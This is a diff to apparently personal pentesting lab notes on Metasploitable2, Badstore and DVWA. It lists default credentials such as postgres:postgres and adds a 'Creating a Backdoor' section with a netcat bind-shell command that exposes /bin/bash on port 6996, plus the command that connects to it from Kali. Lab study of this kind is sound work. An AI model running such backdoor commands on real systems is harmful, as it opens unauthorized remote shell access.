@@ -127,7 +127,15 @@ postgres:postgres
 user:user
 service:service
 ```
-
+### Creating a Backdoor
+* If we want to create our own simple backdoor, we can do the following on Metasploitable2:
+```
+nc -l -p 6996 -e /bin/bash
+```
+* To access the backdoor we can do the following from Kali (Remember to use your own target IP):
+```
+nc 192.168.1.83 6996
+```
 ## Badstore
 
 ## DVWA:
